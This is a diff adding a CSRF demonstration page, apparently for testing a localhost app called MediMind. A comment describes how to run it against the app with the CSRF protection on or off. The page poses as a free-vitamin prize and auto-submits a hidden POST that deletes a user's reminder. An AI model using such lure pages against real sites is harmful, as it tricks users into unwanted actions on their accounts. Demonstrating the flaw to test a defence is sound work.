@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<!-- CSRF DEMO PAGE (new concept 1). Only for our own app on localhost.
+     How to use it:
+       1. Log in to MediMind as sara at http://localhost:5000
+       2. In a second terminal, inside the attack folder:  python -m http.server 8000
+       3. Open http://localhost:8000/csrf_attack.html in the SAME browser
+     The page secretly sends a POST that deletes sara's reminder number 1.
+     CSRF_ON=0 -> the reminder is deleted (attack works)
+     CSRF_ON=1 -> MediMind answers "Error 400" (attack blocked: no csrf_token) -->
+<html>
+<head><meta charset="utf-8"><title>Free vitamins!</title></head>
+<body style="font-family: Arial; text-align: center; padding: 60px">
+  <h1>Congratulations! You won a free vitamin pack!</h1>
+  <p>Claiming your prize...</p>
+  <form id="attack" action="http://localhost:5000/reminders/1/delete" method="post"></form>
+  <script>document.getElementById("attack").submit();</script>
+</body>
+</html>
